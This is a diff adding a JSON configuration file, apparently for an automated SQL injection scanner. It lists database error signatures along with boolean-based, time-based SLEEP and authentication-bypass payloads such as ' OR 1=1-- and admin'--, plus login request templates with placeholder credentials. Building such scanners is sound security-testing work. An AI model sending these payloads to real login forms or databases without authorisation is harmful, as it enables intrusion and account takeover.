@@ -1,0 +1,59 @@
+{
+    "error_signatures": [
+        "you have an error in your sql syntax",
+        "warning: mysql_",
+        "warning: mysqli_",
+        "mysql_fetch",
+        "mysqli_fetch",
+        "mysql_num_rows",
+        "mysqli_num_rows",
+        "sqlstate[",
+        "unclosed quotation mark after the character string",
+        "quoted string not properly terminated",
+        "unterminated quoted string",
+        "pg_query(): query failed",
+        "postgresql error",
+        "sqlite error",
+        "sqlite3::query",
+        "ora-01756",
+        "ora-00933",
+        "odbc sql server driver"
+    ],
+    "boolean_based": {
+        "quote_suffix": "'",
+        "true_condition": "' AND '1'='1",
+        "false_condition": "' AND '1'='2"
+    },
+    "time_based": [
+        "' OR SLEEP({delay})--",
+        "' AND SLEEP({delay})--"
+    ],
+    "auth_bypass": [
+        "' OR 1=1--",
+        "' OR '1'='1'--",
+        "admin'--"
+    ],
+    "auth_body_templates": [
+        {
+            "field": "email",
+            "body": {
+                "email": "swift.invalid@example.invalid",
+                "password": "wrong-password"
+            }
+        },
+        {
+            "field": "username",
+            "body": {
+                "username": "swift-invalid-user",
+                "password": "wrong-password"
+            }
+        },
+        {
+            "field": "user",
+            "body": {
+                "user": "swift-invalid-user",
+                "password": "wrong-password"
+            }
+        }
+    ]
+}
